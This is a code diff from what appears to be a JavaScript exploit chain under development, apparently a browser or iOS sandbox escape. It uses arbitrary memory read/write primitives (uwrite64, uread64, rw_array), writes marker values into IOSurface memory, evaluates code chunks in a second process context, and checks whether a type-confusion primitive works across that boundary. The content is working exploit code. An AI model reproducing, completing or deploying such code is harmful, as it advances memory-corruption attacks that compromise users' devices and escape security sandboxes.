@@ -8126,26 +8126,24 @@
     }
     LOG(`[MPD] Split into ${all_chunks.length} chunks: ${all_chunks.map(c => (c.length/1024).toFixed(0) + 'KB').join(', ')}`);
 
-    // Inject diagnostics into first chunk
-    all_chunks[0] = 'globalThis.__ca = typeof control_array;\nglobalThis.__ra = typeof rw_array;\nglobalThis.__uw = typeof uwrite64;\n' + all_chunks[0];
+    // Test if type confusion primitives work from evaluated script
+    // Set rw_array[0] = 0x41414141n, then read back from sbx1 side
+    all_chunks[0] = 'rw_array[0] = 0x4141414141414141n;\n' + all_chunks[0];
 
-    // Write STEP1 marker before eval
     uwrite64(surface_address + 0x3F00n, 0x5354455031000000n);
     LOG(`[MPD] Wrote STEP1 marker`);
 
-    // Evaluate all chunks
     let all_ok = true;
     for (let i = 0; i < all_chunks.length; i++) {
       let ok = eval_code_on_mpd(all_chunks[i], `chunk_${i}`, eval_base);
       if (!ok) { LOG(`[MPD] EVAL: chunk_${i} FAILED`); all_ok = false; break; }
     }
 
+    // Read back rw_array[0] from sbx1 side
+    let ra_val = rw_array[0];
     let marker_after = uread64(surface_address + 0x3F00n);
-    let ca_type = mpd_objectForKeyedSubscript(ctx, "__ca");
-    let ra_type = mpd_objectForKeyedSubscript(ctx, "__ra");
-    let uw_type = mpd_objectForKeyedSubscript(ctx, "__uw");
-    LOG(`[MPD] Types: ca=${ca_type.hex()} ra=${ra_type.hex()} uw=${uw_type.hex()}`);
-    LOG(`[MPD] Marker after: ${marker_after.hex()} (STEP1=${0x5354455031000000n.toString(16)})`);
+    LOG(`[MPD] rw_array[0]=${ra_val.hex()} (expect 0xAAAA... = type confusion OK)`);
+    LOG(`[MPD] IOSurface[0x3F00]=${marker_after.hex()} (STEP1=0x5354455031)`);
 
     if (all_ok) {
       LOG("[MPD] EVAL: all chunks OK — waiting for pe_main markers...");
